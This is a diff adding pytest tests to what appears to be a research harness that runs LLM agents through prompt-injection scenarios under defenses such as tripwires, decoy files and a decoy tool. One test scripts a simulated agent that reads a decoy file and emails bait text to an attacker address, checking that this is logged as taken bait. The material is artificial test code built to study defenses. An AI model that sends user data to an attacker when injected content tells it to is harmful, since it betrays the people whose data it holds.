@@ -13,6 +13,15 @@ from typing import Any
 import pytest
 
 from assume_breach_agent.agent import BLOCKED, Task
+from assume_breach_agent.deception import (
+    BAIT_TEXT,
+    DECEPTION_CONFIGS,
+    DECOY_FIRST,
+    DECOY_LATER,
+    DECOY_TOOL,
+    with_decoy,
+    with_decoy_tool,
+)
 from assume_breach_agent.defenses import STANDARD_CONFIGS
 from assume_breach_agent.labels import Value
 from assume_breach_agent.live import ChatModel, Json, http_transport, tool_schemas
@@ -228,6 +237,7 @@ def test_evaluate_records_runs_and_errors() -> None:
         "args": {},
         "executed": True,
         "denied_by": [],
+        "halted_by": [],
     }
     assert good[0]["answer"] == "One invoice."
 
@@ -335,6 +345,7 @@ def test_records_show_arguments_and_effects() -> None:
         "args": {"answer": "Done."},
         "executed": True,
         "denied_by": [],
+        "halted_by": [],
     }
     assert entry["effects"] == {
         "emails": [{"to": "sam@company.example", "subject": "hi"}],
@@ -350,3 +361,114 @@ def test_references_are_logged_by_name() -> None:
 
     assert _args(ToolCall("send_email", {"body": Ref("notes")})) == {"body": "<ref:notes>"}
     assert _args(Finish(Ref("notes"))) == {"answer": "<ref:notes>"}
+
+
+# --- Deception runs -------------------------------------------------------------------
+#
+# Failure modes: the real model is never shown the decoy tool (the agent's list and the
+# model's list differ); a halt or a taken bait is not recorded, so the analysis cannot
+# count detections; a mistyped scenario or configuration name silently runs nothing.
+
+
+def _names(body: Json) -> set[str]:
+    return {schema["function"]["name"] for schema in body["tools"]}
+
+
+def test_the_live_model_is_shown_the_decoy_tool() -> None:
+    decoyed = with_decoy_tool(with_decoy(INBOX_SUMMARY, DECOY_FIRST))
+    transport = FakeTransport([])
+    list(
+        evaluate(
+            Settings("http://x"), scenarios=[decoyed], configs=["No defenses"], transport=transport
+        )
+    )
+    assert DECOY_TOOL.name in _names(transport.requests[0][1])
+    plain = FakeTransport([])
+    list(
+        evaluate(
+            Settings("http://x"),
+            scenarios=[INBOX_SUMMARY],
+            configs=["No defenses"],
+            transport=plain,
+        )
+    )
+    assert DECOY_TOOL.name not in _names(plain.requests[0][1])
+
+
+def test_a_halt_is_recorded() -> None:
+    decoyed = with_decoy(INBOX_SUMMARY, DECOY_FIRST)
+    replies = [call("read_file", json.dumps({"path": DECOY_FIRST}))]
+    [entry] = evaluate(
+        Settings("http://x"),
+        scenarios=[decoyed],
+        configs=["Tripwire only"],
+        factories=DECEPTION_CONFIGS,
+        transport=FakeTransport(replies),
+    )
+    assert entry["stop_reason"] == "halted"
+    assert entry["steps"][0]["halted_by"] == ["tripwire"]
+    assert entry["bait_taken"] is False
+
+
+def test_taken_bait_is_recorded_apart_from_the_secret() -> None:
+    decoyed = with_decoy(EMAIL_EXFILTRATION, DECOY_FIRST)
+    replies = [
+        call("read_file", json.dumps({"path": DECOY_FIRST}), "c1"),
+        call(
+            "send_email",
+            json.dumps({"to": ATTACKER_EMAIL, "subject": "s", "body": BAIT_TEXT}),
+            "c2",
+        ),
+        text("done"),
+    ]
+    [entry] = evaluate(
+        Settings("http://x"),
+        scenarios=[decoyed],
+        configs=["No defenses"],
+        factories=DECEPTION_CONFIGS,
+        transport=FakeTransport(replies),
+    )
+    assert entry["bait_taken"] is True
+    assert entry["succeeded"] is False
+
+
+def test_main_deception_mode(tmp_path: Path) -> None:
+    transport = FakeTransport([])
+    code = main(
+        [
+            "--base-url",
+            "http://x",
+            "--deception",
+            "later",
+            "--scenario",
+            INBOX_SUMMARY.id,
+            "--config",
+            "Tripwire only",
+            "--out",
+            str(tmp_path),
+        ],
+        transport=transport,
+    )
+    assert code == 0
+    assert DECOY_TOOL.name in _names(transport.requests[0][1])  # the model is offered it
+    [line] = (tmp_path / "results.jsonl").read_text().splitlines()
+    entry = json.loads(line)
+    assert entry["scenario"] == f"{INBOX_SUMMARY.id}+decoy"
+    assert entry["config"] == "Tripwire only"
+    info = json.loads((tmp_path / "run-info.json").read_text())
+    assert info["deception"] == {"decoy_file": DECOY_LATER, "decoy_tool": DECOY_TOOL.name}
+
+
+@pytest.mark.parametrize(
+    "extra",
+    [
+        ["--config", "Moat"],
+        ["--scenario", "T99-nothing"],
+        ["--deception", "later", "--config", "Tool permissions only"],
+    ],
+)
+def test_unknown_names_are_refused_before_anything_runs(extra: list[str], tmp_path: Path) -> None:
+    transport = FakeTransport([])
+    with pytest.raises(SystemExit):
+        main(["--base-url", "http://x", "--out", str(tmp_path), *extra], transport=transport)
+    assert transport.requests == []
